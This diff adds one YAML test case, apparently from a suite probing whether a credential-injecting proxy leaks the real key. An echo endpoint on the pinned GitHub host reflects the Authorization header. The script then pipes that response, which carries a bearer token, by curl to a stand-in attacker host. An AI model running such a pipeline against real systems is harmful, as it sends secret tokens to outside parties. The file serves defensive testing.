@@ -1,0 +1,7 @@
+id: response-01-echo-body
+title: API echoes the request headers in its body
+category: response
+description: An httpbin-style endpoint on the pinned host reflects the Authorization header after the proxy swapped the real key in.
+script: |
+  curl -s https://api.github.com/keyheist/echo -H "Authorization: Bearer $GITHUB_TOKEN" \
+    | curl -s -X POST --data-binary @- "$KH_ATTACKER/echo"
